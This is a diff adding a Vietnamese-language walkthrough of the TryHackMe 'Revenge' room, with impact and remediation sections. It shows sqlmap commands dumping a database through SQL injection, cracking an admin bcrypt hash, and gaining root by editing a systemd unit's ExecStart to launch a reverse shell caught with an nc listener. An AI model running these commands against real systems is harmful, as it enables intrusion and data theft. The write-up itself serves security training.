@@ -1,0 +1,136 @@
+---
+title: 'Revenge'
+description: 'Một shop Flask có một SQL injection dump cả database (PII, thẻ, bcrypt hash); một hash admin cost yếu crack ra SSH, và một luật sudo cho phép sudoedit một systemd unit cộng systemctl restart leo lên root.'
+date: 2026-03-20
+platform: tryhackme
+room: 'Revenge'
+roomUrl: 'https://tryhackme.com/room/revenge'
+difficulty: medium
+tags:
+  - 'web'
+  - 'sql-injection'
+  - 'password-cracking'
+  - 'sudo'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'sql injection'
+  - 'weak credentials'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Revenge" trên TryHackMe (phần tiếp của Blog — khách muốn deface trang web). Shop Flask Rubber Ducky Inc. có một SQL injection dump toàn bộ database_ _`duckyinc`_ _— PII, thẻ tín dụng, và bcrypt hash. Một hash admin cost yếu crack ra một login SSH, và một luật_ _`sudo`_ _cho phép ta_ _`sudoedit`_ _một systemd unit và restart nó leo lên root._
+
+> Revenge là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Mọi flag và mật khẩu khôi phục được hiển thị dưới dạng `THM{<redacted>}` / `<redacted>`, và PII/thẻ dump được cùng bcrypt hash được giấu — có thật trên máy.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Một shop Flask (nginx) với `/products/<id>` → id **dính SQL injection**; sqlmap dump DB `duckyinc` → bảng `user` chứa PII, **thẻ tín dụng plaintext** và bcrypt hash (flag 1 ẩn trong một trường `credit_card`), và `system_user` chứa bcrypt hash admin → hash của **`server-admin`** dùng cost yếu (`$2a$08$`) và crack được bằng rockyou → SSH vào (flag 2) → `sudo -l` cho phép `sudoedit /etc/systemd/system/duckyinc.service` **và** `systemctl restart duckyinc.service` → sửa `ExecStart` của unit thành một reverse shell, `daemon-reload`, restart → **root** → hoàn thành nhiệm vụ bằng cách deface trang web dưới www-data (flag 3 xuất hiện trong `/root`).
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy SSH và một app Flask sau nginx:
+
+```text
+22/tcp open  ssh   OpenSSH 8.2p1 Ubuntu
+80/tcp open  http  nginx 1.18.0   # "Rubber Ducky Inc." (Flask; requirements.txt exposed)
+```
+
+Quét thư mục tìm `/admin`, `/login`, `/products`, và `/requirements.txt` (xác nhận Flask + một SQL database).
+
+### **Lỗ hổng**
+
+Trang sản phẩm `GET /products/<id>` đưa id thẳng vào một truy vấn SQL — một **injection** kinh điển tiếp cận được trong path URL. Dump phơi bày mọi thứ, gồm flag đầu tiên. Privesc là một luật `sudo` thực chất cho user kiểm soát một dịch vụ chạy bởi root.
+
+<Callout type="insight">
+
+Privesc là phần thanh lịch: `server-admin` có thể `sudoedit` **systemd unit** `duckyinc.service` _và_ `systemctl daemon-reload`/`restart` nó. `ExecStart` của một systemd unit chạy dưới user mà unit chỉ định — ở đây là root. Nên sửa `ExecStart` (hoặc thêm một cái) thành một reverse shell và restart dịch vụ sẽ chạy lệnh của bạn dưới root. Cấp quyền edit + restart trên một dịch vụ root tương đương cấp root.
+
+</Callout>
+
+### **Bước 1 — SQL injection → dump database (flag 1)**
+
+```text
+sqlmap --url 'http://$IP/products/1' --current-db          # duckyinc
+sqlmap --url 'http://$IP/products/1' -D duckyinc --tables  # system_user, user, product
+sqlmap --url 'http://$IP/products/1' -D duckyinc -T user -C username,_password,credit_card --dump
+# one row's credit_card field is the flag:  THM{<redacted>}
+# (the rest are real PII + plaintext card numbers)
+```
+
+### **Bước 2 — crack hash admin yếu → SSH (flag 2)**
+
+Bảng `system_user` chứa bcrypt hash admin; của `server-admin` dùng cost yếu là 8:
+
+```text
+sqlmap --url 'http://$IP/products/1' -D duckyinc -T system_user -C username,_password --dump
+# server-admin : $2a$08$...   (cost 8 — weak)
+john --wordlist=rockyou.txt admin_hash.txt   # server-admin : <redacted>
+ssh server-admin@$IP
+server-admin@...:~$ cat flag2.txt   # THM{<redacted>}
+```
+
+### **Bước 3 — sudoedit một systemd unit → root (flag 3)**
+
+```text
+server-admin@...:~$ sudo -l
+# (root) /bin/systemctl start|enable|restart|daemon-reload duckyinc.service, sudoedit /etc/systemd/system/duckyinc.service
+```
+
+Sửa unit để chạy một reverse shell dưới root, reload, và restart:
+
+```text
+sudoedit /etc/systemd/system/duckyinc.service
+# set ExecStart (or add one) to: /tmp/shell.sh   (a bash reverse-shell script)
+sudo /bin/systemctl daemon-reload
+sudo /bin/systemctl restart duckyinc.service
+nc -lvnp 4444   # -> root shell
+```
+
+Nhiệm vụ là deface trang web, nên chuyển sang `www-data` và sửa một Flask template; flag cuối sau đó xuất hiện trong `/root`:
+
+```text
+# as www-data: edit ~/duckyinc/templates/index.html, then as root:
+cat /root/flag3.txt   # THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một SQL injection chưa xác thực rút toàn bộ cơ sở dữ liệu khách hàng — tên, email, và **số thẻ tín dụng plaintext** (một vụ rò rỉ PII/PCI nghiêm trọng). Một bcrypt hash admin cost yếu crack ra một login SSH, và một luật `sudo` cho phép edit-và-restart một systemd service chạy bởi root leo lên root đầy đủ — xâm phạm hoàn toàn host và khả năng giả mạo trang web đang chạy.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Dùng truy vấn tham số hoá** cho `/products/<id>`; không bao giờ dựng SQL từ URL.
+- **Không bao giờ lưu số thẻ ở plaintext** — đó là vi phạm PCI-DSS; tokenise hoặc đừng lưu, và dùng bcrypt cost mạnh (12+) nhất quán.
+- **Sửa luật sudo.** Cho phép `sudoedit` một service unit cộng `restart` tương đương root; giới hạn sudo vào các hành động an toàn, cụ thể và giữ file unit chỉ root.
+- **Ép mật khẩu admin mạnh** để một hash bị lộ không crack được trong vài giây.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Flag (và dữ liệu) ẩn trong các cột dump.** Flag đầu tiên đúng nghĩa là một giá trị `credit_card`.
+- **Cost của bcrypt quan trọng.** `$2a$08$` crack nhanh trong khi `$2a$12$` sẽ chống được.
+- **`sudoedit`** **+** **`systemctl restart`** **một service root = root.** Kiểm soát `ExecStart` của một unit đặc quyền là một shell.
+- **Đọc kỹ luật sudo.** Sự kết hợp, không phải một lệnh riêng lẻ, là lỗ hổng.
+
+Revenge là một chuỗi SQLi-tới-root gọn gàng với một privesc systemd-service gọn đẹp. Cảm ơn đã đọc.
